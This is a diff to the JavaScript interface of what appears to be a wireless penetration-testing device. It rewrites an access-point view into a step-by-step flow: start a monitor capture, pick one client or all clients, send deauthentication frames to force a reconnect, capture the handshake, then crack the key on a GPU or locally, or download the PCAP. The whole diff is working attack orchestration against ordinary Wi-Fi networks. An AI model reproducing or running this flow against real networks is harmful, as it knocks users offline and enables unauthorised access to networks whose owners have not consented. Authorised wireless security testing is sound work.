@@ -1524,68 +1524,103 @@
 		}
 		function renderAp(c) {
 			var log = h('pre', { class: 'ddk-job-output' }, '');
-			var activeJob = null, timer = null, captureJob = null, clientsBox = h('div', {});
+			var steps = h('div', {});
+			var state = { captureJob: null, client: '', clients: [] };
 			function say(line) { log.textContent += (log.textContent ? '\n' : '') + line; log.scrollTop = log.scrollHeight; }
-			async function poll() {
-				if (!activeJob) return;
-				try {
-					var st = await exec(['job', 'status', activeJob]);
-					var out = jobOutput(st);
-					if (out) log.textContent = out;
-					if (TERMINAL_JOB.indexOf(st.status) >= 0) { clearTimeout(timer); activeJob = null; }
-					else timer = setTimeout(poll, 2000);
-				} catch (e) { timer = setTimeout(poll, 3000); }
-			}
-			async function startAction(actionId, options) {
-				try {
-					var prep = await exec(['action', 'prepare', actionId, structuredEnvelope(options)]);
-					var job = await exec(['job', 'start', prep.prepared_id]);
-					activeJob = job.id;
-					if (actionId === 'wireless.monitor') captureJob = job.id;
-					say('Started ' + actionId + ' job ' + job.id);
-					poll();
-				} catch (e) { say('Error: ' + e.message); }
-			}
 			var phyPromise = exec(['action', 'describe', 'wireless.monitor']).then(function (s) {
 				var f = (s.fields || []).filter(function (x) { return x.name === 'phy'; })[0];
 				return f && f.options && f.options[0] && f.options[0].value;
 			});
-			var controls = h('div', { class: 'ddk-action-row' },
-				button('Listen for clients', 'ddk-button-primary', async function () {
-					var phy = await phyPromise;
-					if (!phy) { say('No radio available'); return; }
-					await stopRunningMonitor();
-					startAction('wireless.monitor', { phy: phy, channel: 0, duration: 0, packet_count: 0, snaplen: 0, filter: '' });
-				}),
-				button('Deauth clients', 'ddk-button', async function () {
-					var phy = await phyPromise;
-					if (!phy) { say('No radio available'); return; }
-					startAction('wireless.deauth', { phy: phy, channel: 0, ap: c.bssid, client: '00:00:00:00:00:00', count: 10 });
-				}),
-				button('Show clients', 'ddk-button', async function () {
-					if (!captureJob) { say('Start "Listen for clients" first.'); return; }
-					try {
-						var r = await exec(['capture', 'clients', captureJob]);
-						replace(clientsBox, h('p', { class: 'ddk-muted' }, 'Devices seen in the capture (' + r.frames + ' frames):'));
-						(r.devices || []).filter(function (d) { return d.mac !== c.bssid.toLowerCase(); }).slice(0, 20).forEach(function (d) {
-							clientsBox.appendChild(button(d.mac + ' · ' + (d.vendor || 'unknown vendor') + ' · ' + d.frames + ' frames', 'ddk-button-secondary', async function () {
-								var phy = await phyPromise;
-								startAction('wireless.deauth', { phy: phy, channel: 0, ap: c.bssid, client: d.mac, count: 10 });
-							}));
+			async function pollJob(id, onDone) {
+				try {
+					var st = await exec(['job', 'status', id]);
+					var out = jobOutput(st);
+					if (out) log.textContent = out;
+					if (TERMINAL_JOB.indexOf(st.status) >= 0) { if (onDone) onDone(st); return; }
+					setTimeout(function () { pollJob(id, onDone); }, 2000);
+				} catch (e) { setTimeout(function () { pollJob(id, onDone); }, 3000); }
+			}
+			async function startAction(actionId, options, onJob, onDone) {
+				try {
+					var prep = await exec(['action', 'prepare', actionId, structuredEnvelope(options)]);
+					var job = await exec(['job', 'start', prep.prepared_id]);
+					say('Started ' + actionId + ' job ' + job.id);
+					if (onJob) onJob(job);
+					pollJob(job.id, onDone);
+					return job;
+				} catch (e) { say('Error: ' + e.message); return null; }
+			}
+			function draw() {
+				var s1 = h('div', {},
+					h('h4', {}, 'Step 1 — Listen on this AP\'s channel'),
+					button(state.captureJob ? 'Listening… (restart)' : 'Start listening', 'ddk-button-primary', async function () {
+						var phy = await phyPromise;
+						if (!phy) { say('No radio available'); return; }
+						await stopRunningMonitor();
+						await startAction('wireless.monitor', { phy: phy, channel: 0, duration: 0, packet_count: 0, snaplen: 0, filter: '' }, function (job) { state.captureJob = job.id; draw(); });
+					}),
+					h('p', { class: 'ddk-muted' }, state.captureJob ? 'Capture job ' + state.captureJob + ' running.' : 'Not started.')
+				);
+				var s2 = h('div', {},
+					h('h4', {}, 'Step 2 — Pick a client to deauth'),
+					button('Show clients', 'ddk-button', async function () {
+						if (!state.captureJob) { say('Start listening first.'); return; }
+						try {
+							var r = await exec(['capture', 'clients', state.captureJob]);
+							state.clients = (r.devices || []).filter(function (d) { return d.mac !== c.bssid.toLowerCase(); }).slice(0, 20);
+							draw();
+						} catch (e) { say('Client list failed: ' + e.message); }
+					}),
+					h('div', { class: 'ddk-action-row' },
+						button('All clients', state.client === '' ? 'ddk-button-primary' : 'ddk-button-secondary', function () { state.client = ''; draw(); }),
+						state.clients.map(function (d) {
+							return button(d.mac + ' · ' + (d.vendor || 'unknown') + ' · ' + d.frames + ' frames', state.client === d.mac ? 'ddk-button-primary' : 'ddk-button-secondary', function () { state.client = d.mac; draw(); });
+						})
+					),
+					h('p', { class: 'ddk-muted' }, state.client ? 'Selected: ' + state.client : 'Selected: all clients of this AP')
+				);
+				var s3 = h('div', {},
+					h('h4', {}, 'Step 3 — Deauth & capture the reconnect'),
+					button('Deauth & capture reconnect', 'ddk-button-primary', async function () {
+						if (!state.captureJob) { say('Start listening first.'); return; }
+						var phy = await phyPromise;
+						if (!phy) { say('No radio available'); return; }
+						await startAction('wireless.deauth', { phy: phy, channel: 0, ap: c.bssid, client: state.client || '00:00:00:00:00:00', count: 10 }, null, async function () {
+							say('Deauth finished; keeping the capture open 15 s for the reconnect…');
+							await sleep(15000);
+							await exec(['job', 'stop', state.captureJob]);
+							say('Capture stopped.');
+							draw();
 						});
-					} catch (e) { say('Client list failed: ' + e.message); }
-				}),
-				button('Crack & decrypt on device', 'ddk-button', async function () {
-					if (!captureJob) { say('Start "Listen for clients" first.'); return; }
-					startAction('wireless.crack', { job: captureJob, wordlist: '', bssid: c.bssid, ssid: c.essid || '', target: 'auto', duration: 300, output_mib: 16 });
-				}),
-				button('Capture handshake (deauth + listen)', 'ddk-button', function () { wifiHandshakeFlow(c.bssid, c.essid || c.bssid); }),
-				button('Stop job', 'ddk-button-secondary', async function () { if (activeJob) await exec(['job', 'stop', activeJob]); }),
-				button('← Back', 'ddk-button-secondary', function () { renderList(); })
-			);
+					})
+				);
+				var s4 = h('div', {},
+					h('h4', {}, 'Step 4 — Result'),
+					h('div', { class: 'ddk-action-row' },
+						button('Send to GPU', 'ddk-button-primary', async function () {
+							if (!state.captureJob) { say('No capture yet.'); return; }
+							await startAction('wireless.crack', { job: state.captureJob, wordlist: '', bssid: c.bssid, ssid: c.essid || '', target: 'gpu', duration: 300, output_mib: 16 });
+						}),
+						button('Decrypt locally', 'ddk-button', async function () {
+							if (!state.captureJob) { say('No capture yet.'); return; }
+							await startAction('wireless.crack', { job: state.captureJob, wordlist: '', bssid: c.bssid, ssid: c.essid || '', target: 'local', duration: 300, output_mib: 16 });
+						}),
+						button('Download PCAP (retain)', 'ddk-button-secondary', async function () {
+							if (!state.captureJob) { say('No capture yet.'); return; }
+							try {
+								var st = await exec(['job', 'status', state.captureJob]);
+								(st.artifacts || []).forEach(function (a) { if (a.name === 'wireless.pcap') downloadOperatorArtifact(st, a); });
+							} catch (e) { say('Download failed: ' + e.message); }
+						})
+					)
+				);
+				replace(steps, s1, s2, s3, s4);
+			}
+			draw();
 			view(h('div', {},
 				h('p', { class: 'ddk-muted' }, (c.essid || '(hidden SSID)') + ' · ' + c.bssid + (c.vendor ? ' (' + c.vendor + ')' : '') + ' · ch ' + c.channel + ' · ' + c.rssi + ' dBm'),
-				controls, clientsBox, log));
+				steps, log,
+				button('← Back to AP list', 'ddk-button-secondary', function () { renderList(); })));
 		}
 		renderList();
 	}
